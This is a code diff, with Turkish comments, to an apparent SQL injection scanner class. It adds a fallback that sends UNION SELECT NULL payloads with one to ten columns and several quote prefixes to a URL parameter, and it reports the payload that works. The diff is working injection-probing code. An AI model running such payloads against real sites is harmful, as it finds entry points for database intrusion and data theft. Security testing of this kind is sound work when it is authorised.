@@ -295,7 +295,32 @@ class SQLiScanner:
             # ORDER BY ile sutun sayisini bul
             col_count = self._find_column_count(url, param_name)
             
-            if col_count > 0:
+            # Eger ORDER BY calismadiysa, UNION ile direkt dene (1-10 sutun)
+            if col_count == 0:
+                logger.info("ORDER BY failed, trying direct UNION...")
+                for test_cols in range(1, 11):
+                    nulls = ','.join(['NULL'] * test_cols)
+                    
+                    for prefix in ["55", "55'", "1'"]:
+                        payload = f"{prefix} UNION SELECT {nulls}"
+                        test_url = self._inject_payload(url, param_name, payload)
+                        
+                        try:
+                            response = self.session.get(test_url, timeout=self.timeout)
+                            
+                            if response.status_code == 200 and len(response.content) > 10000:
+                                logger.info(f"UNION SUCCESS with {test_cols} columns!")
+                                return {
+                                    'type': 'Union-based',
+                                    'parameter': param_name,
+                                    'payload': payload,
+                                    'confidence': 'High',
+                                    'columns': test_cols
+                                }
+                        except:
+                            continue
+            
+            elif col_count > 0:
                 logger.info(f"Found {col_count} columns")
                 
                 # UNION SELECT ile test et - hem numeric hem string
